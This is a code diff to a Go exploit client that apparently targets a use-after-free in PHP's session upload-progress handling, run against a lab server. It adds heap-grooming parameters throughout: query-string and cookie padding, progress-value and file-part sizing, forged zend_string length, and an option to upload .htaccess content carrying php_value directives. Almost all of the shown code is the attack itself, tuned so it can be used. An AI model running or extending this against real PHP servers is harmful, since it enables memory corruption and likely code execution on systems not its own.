@@ -14,6 +14,7 @@ import (
 	"flag"
 	"fmt"
 	"io"
+	"log"
 	"net"
 	"net/textproto"
 	"os"
@@ -33,6 +34,9 @@ type part struct {
 var (
 	writeChunk = 1 << 20
 	writeDelay = time.Duration(0)
+	// prodGap is the pause between the producer's response and the consumer
+	// request on the same keep-alive connection.
+	prodGap = 200 * time.Millisecond
 )
 
 func buildMultipart(parts []part, boundary string) []byte {
@@ -77,10 +81,74 @@ func rotateParts(size int) []part {
 // renames session.name, so -sname must match it there.
 var sessionName = "PHPSESSID"
 
+// progressName is the upload-progress POST field; the lab ruler renames
+// session.upload_progress.name, so -pname must match it there.
+var progressName = "PHP_SESSION_UPLOAD_PROGRESS"
+
+// pvLen is the length of the posted upload-progress value. PHP stores the
+// progress entry under upload_progress.prefix + value, so this length sets the
+// size of the session data that gets serialized and therefore the size class of
+// the chunk the freed arData slot is reused for.
+var pvLen = 3
+
+// queryExtra is appended to the request path so PHP allocates $_GET entries
+// before the script starts the session, and cookieExtra adds pairs to the
+// Cookie header, which PHP parses into the same arena. Both change what
+// occupies the freed slot between the free and the re-read.
+var queryExtra, cookieExtra string
+
+// cookieSession also presents the session id in the Cookie header, which is
+// where PHP looks first. The POST field alone makes the handler take its
+// fallback path, so the two sources can land the id in different chunks.
+var cookieSession string
+
+func buildQuery(count, size int) string {
+	if count <= 0 {
+		return ""
+	}
+	var b strings.Builder
+	b.WriteString("?")
+	for i := 0; i < count; i++ {
+		if i > 0 {
+			b.WriteString("&")
+		}
+		fmt.Fprintf(&b, "g%04d=", i)
+		b.WriteString(strings.Repeat("q", max(1, size)))
+	}
+	return b.String()
+}
+
+func buildCookies(count, size int) string {
+	if count <= 0 {
+		return ""
+	}
+	var b strings.Builder
+	for i := 0; i < count; i++ {
+		if i > 0 {
+			b.WriteString("; ")
+		}
+		fmt.Fprintf(&b, "c%04d=", i)
+		b.WriteString(strings.Repeat("k", max(1, size)))
+	}
+	return b.String()
+}
+
+func pvBytes() []byte {
+	if pvLen <= 3 {
+		return []byte("pwn")[:max(1, pvLen)]
+	}
+	b := make([]byte, pvLen)
+	copy(b, "pwn")
+	for i := 3; i < pvLen; i++ {
+		b[i] = 'p'
+	}
+	return b
+}
+
 func warmupParts() []part {
 	return []part{
 		{name: sessionName, data: []byte("attacksessionid0001")},
-		{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
+		{name: progressName, data: pvBytes()},
 	}
 }
 
@@ -91,8 +159,8 @@ func producerParts(hugeMB int) []part {
 	}
 	parts = append(parts,
 		part{name: sessionName, data: []byte{0}},
-		part{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
-		part{name: "f", filename: "a.txt", data: bytes64()},
+		part{name: progressName, data: pvBytes()},
+		part{name: "f", filename: fileName, data: fileBytes()},
 		part{name: "big", data: bytesN(hugeMB*1024*1024, 'B')},
 	)
 	return parts
@@ -101,7 +169,7 @@ func producerParts(hugeMB int) []part {
 func consumerParts(n, fillLen int) []part {
 	parts := []part{
 		{name: sessionName, data: []byte("attacksessionid0001")},
-		{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
+		{name: progressName, data: pvBytes()},
 	}
 	for i := 0; i < n; i++ {
 		v := fmt.Sprintf("v%04d", i) + strings.Repeat("x", fillLen-5)
@@ -158,6 +226,33 @@ var ulen uint64 = 0x1000
 // would make the len store land in the wrong word.
 var foff int = 0
 
+// fileSize and fileName size and name the $_FILES part of the producer. The
+// page prints "fp as $fp", so the upload's file pointer is live in the request;
+// the part's length is another allocation competing for the freed arData slot.
+var fileSize = 64
+var fileName = "a.txt"
+
+// fileContent, when set, replaces the filler bytes of the $_FILES part. It is
+// how an .htaccess upload actually carries php_value directives: without it the
+// uploaded file is just 'F' repeated, which Apache reads as inert directives.
+var fileContent []byte
+
+func fileBytes() []byte {
+	if len(fileContent) == 0 {
+		return bytesN(fileSize, 'F')
+	}
+	if fileSize <= len(fileContent) {
+		return fileContent[:fileSize]
+	}
+	// Pad past the directives with filler so the same part can size the heap.
+	b := make([]byte, fileSize)
+	copy(b, fileContent)
+	for i := len(fileContent); i < fileSize; i++ {
+		b[i] = 'F'
+	}
+	return b
+}
+
 // oneShot sends a single request on its own connection, matching the
 // published tool's per-request connection model.
 func oneShot(host string, plain bool, path string, body []byte, boundary string) {
@@ -172,11 +267,22 @@ func oneShot(host string, plain bool, path string, body []byte, boundary string)
 }
 
 func post(conn net.Conn, br *bufio.Reader, host, path string, body []byte, boundary string, keepalive string) (int, []byte, error) {
-	hdr := "POST " + path + " HTTP/1.1\r\n" +
+	hdr := "POST " + path + queryExtra + " HTTP/1.1\r\n" +
 		"Host: " + host + "\r\n" +
 		"Content-Type: multipart/form-data; boundary=" + boundary + "\r\n" +
 		"Content-Length: " + strconv.Itoa(len(body)) + "\r\n" +
-		"Connection: " + keepalive + "\r\n\r\n"
+		"Connection: " + keepalive + "\r\n"
+	if cookieExtra != "" || cookieSession != "" {
+		var cvals []string
+		if cookieSession != "" {
+			cvals = append(cvals, sessionName+"="+cookieSession)
+		}
+		if cookieExtra != "" {
+			cvals = append(cvals, cookieExtra)
+		}
+		hdr += "Cookie: " + strings.Join(cvals, "; ") + "\r\n"
+	}
+	hdr += "\r\n"
 	errc := make(chan error, 1)
 	go func() {
 		_, werr := io.WriteString(conn, hdr)
@@ -354,6 +460,7 @@ func main() {
 	timeout := flag.Duration("timeout", 180*time.Second, "deadline per request")
 	chunk := flag.Int("chunk", 1<<20, "request body write chunk in bytes")
 	delay := flag.Duration("delay", 0, "pause between write chunks, e.g. 300ms")
+	pgap := flag.Duration("pgap", 200*time.Millisecond, "pause between the producer response and the consumer request")
 	predup := flag.Int("predup", 1, "producer passes before the consumer")
 	fill := flag.Int("fill", 48, "consumer filler field length in bytes")
 	plain := flag.Bool("plain", false, "use plain HTTP instead of HTTPS")
@@ -364,12 +471,36 @@ func main() {
 	dump := flag.String("dump", "", "write the producer and consumer bodies to this prefix")
 	body := flag.String("body", "", "write the last pair's response bodies to this prefix")
 	sname := flag.String("sname", "PHPSESSID", "session field and cookie name")
+	pname := flag.String("pname", "PHP_SESSION_UPLOAD_PROGRESS", "upload progress POST field name")
+	pvlen := flag.Int("pvlen", 3, "posted upload-progress value length; sizes the serialized session chunk")
 	ulenFlag := flag.Int("ulen", 0x1000, "forged zend_string.len, picks the free-list size class")
 	foffFlag := flag.Int("foff", 0, "shift the forged zend_string header by this many bytes")
+	fsize := flag.Int("fsize", 64, "uploaded file part length in bytes")
+	fname := flag.String("fname", "a.txt", "uploaded file part filename")
+	ffile := flag.String("ffile", "", "read the uploaded file part bytes from this local file")
+	gn := flag.Int("gn", 0, "query-string parameter count; allocates $_GET entries")
+	glen := flag.Int("glen", 8, "query-string parameter value length")
+	cn := flag.Int("cn", 0, "extra Cookie header pairs; allocates cookie entries")
+	clen := flag.Int("clen", 8, "extra Cookie header pair value length")
+	ck := flag.String("ck", "", "also present the session id in the Cookie header, with this value")
 	flag.Parse()
+	cookieSession = *ck
+	queryExtra = buildQuery(*gn, *glen)
+	cookieExtra = buildCookies(*cn, *clen)
 	sessionName = *sname
+	progressName = *pname
 	ulen = uint64(*ulenFlag)
 	foff = *foffFlag
+	pvLen = *pvlen
+	fileSize = *fsize
+	fileName = *fname
+	if *ffile != "" {
+		b, err := os.ReadFile(*ffile)
+		if err != nil {
+			log.Fatalf("read -ffile: %v", err)
+		}
+		fileContent = b
+	}
 	reqTimeout = *timeout
 	if *predup < 1 {
 		*predup = 1
@@ -388,6 +519,7 @@ func main() {
 		writeChunk = 1 << 20
 	}
 	writeDelay = *delay
+	prodGap = *pgap
 	if *host == "" {
 		fmt.Fprintln(os.Stderr, "-host required")
 		os.Exit(2)
@@ -429,7 +561,7 @@ func main() {
 			for k := 0; k < *predup; k++ {
 				pstat, praw, perr = post(kconn, kbr, *host, *path, buildMultipart(producerParts(*hugeMB), bp), bp, "keep-alive")
 			}
-			time.Sleep(200 * time.Millisecond)
+			time.Sleep(prodGap)
 			cstat, craw, cerr = post(kconn, kbr, *host, *path, buildMultipart(consumerParts(*n, *fill), bc), bc, "keep-alive")
 		} else {
 			// The published exploit opens a fresh connection per request, which
